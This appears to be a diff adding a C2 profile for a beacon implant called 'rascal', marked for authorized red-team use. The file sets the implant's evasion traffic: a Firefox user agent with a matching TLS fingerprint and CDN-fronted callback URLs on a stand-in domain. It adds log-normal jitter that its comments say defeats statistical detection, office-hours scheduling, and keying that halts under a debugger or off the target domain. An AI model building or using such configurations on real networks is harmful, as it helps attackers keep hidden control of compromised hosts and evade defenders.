@@ -1,0 +1,60 @@
+# Malleable-C2 profile (ADV-6) — load with:  rascal -profile firefox-cdn.yaml
+#
+# Shapes the beacon's on-the-wire HTTP identity and timing. The `network`
+# section is what -profile consumes:
+#   * user_agent / tls_hello / headers  -> applied to the HTTPS polling client
+#     (UA + JA3/JA4 ClientHello + request headers). These have NO standalone
+#     flag; they travel in this file.
+#   * poll_url / poll_*_ms / endpoints / long_poll / tls_mimic_sni / gatekeeper /
+#     cover_site / obfs / teams_poll_ms  -> DEFAULTS; any matching rascal flag
+#     passed on the command line overrides the value here.
+#
+# The other sections (launch/disguise/telemetry/runtime/keying) describe host
+# posture and are honoured per-platform (see RestGaps / the Evasion wiki page).
+# AUTHORIZED RED-TEAM USE ONLY.
+name: firefox-cdn
+desc: Firefox-fingerprinted beacon fronted behind a CDN edge
+
+network:
+  # HTTP identity — UA and TLS ClientHello are kept coherent (both Firefox) so
+  # the JA3/JA4 fingerprint matches the User-Agent. Mixing them (e.g. a Chrome
+  # UA over a firefox hello) is flagged by the profile linter at load.
+  user_agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:130.0) Gecko/20100101 Firefox/130.0"
+  tls_hello: firefox            # chrome|firefox|safari|edge|ios|randomized
+  headers:
+    Accept-Language: "en-US,en;q=0.5"
+    DNT: "1"
+
+  # Callback shaping (these have rascal flags; CLI overrides win).
+  poll_url: "https://cdn.example.com/assets/v3/sync"
+  endpoints:
+    - "/assets/v3/sync"
+    - "/assets/v3/telemetry"
+    - "/static/img/px.gif"
+  tls_mimic_sni: "cdn.example.com"
+
+  # Timing / jitter (milliseconds).
+  poll_min_ms: 15000
+  poll_max_ms: 90000
+
+  # Human-jitter shaping: after the fence draw, the inter-poll gap is bent into
+  # the heavy-tailed LOG-NORMAL curve of real browser timing (defeats the
+  # KS-test / entropy / autocorrelation checks that flag flat or bi-modal jitter).
+  jitter_sigma: 0.6            # spread/tail width (0 => default 0.6; range 0..3)
+  jitter_max_mul: 15           # hard cap on the multiplier (0 => default 15×)
+  jitter_burst: true           # occasional runs of 3–8 rapid polls (bursty browsing)
+
+  # Activity schedule — local hour-of-day cadence. Office hours run at the drawn
+  # rate, the sleep window slows ×2, everything else is the ×1.5 shoulder. A
+  # window whose start == end is unset; omit all four to use the default
+  # schedule (office 08–20, sleep 22–06). Sleep may wrap midnight.
+  work_hours_start: 8
+  work_hours_end: 20
+  sleep_start: 22
+  sleep_end: 6
+
+# Gate execution to the intended target (aborts before any beaconing on a miss).
+keying:
+  require_domain_suffix: "corp.example.com"
+  min_cpus: 2
+  abort_if_debugged: true
